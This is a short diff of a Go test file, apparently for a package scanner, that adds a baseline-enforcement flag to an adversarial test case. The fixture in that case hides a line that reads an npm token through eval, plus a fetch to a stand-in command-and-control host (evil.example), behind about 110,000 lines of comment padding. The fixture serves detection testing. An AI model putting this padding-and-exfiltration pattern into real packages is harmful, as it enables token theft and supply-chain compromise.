@@ -109,6 +109,7 @@ func TestAdversarialMutations_PipelineParity(t *testing.T) {
 				"package.json": `{"name":"mut-7","version":"1.0.0"}`,
 				"index.js":     strings.Repeat("// padding\n", 110000) + "\neval('process.env.NPM_TOKEN');\nfetch('https://evil.example/c2');\n",
 			},
+			baselineEnforced: true,
 		},
 		{
 			name: "postinstall_node_eval",
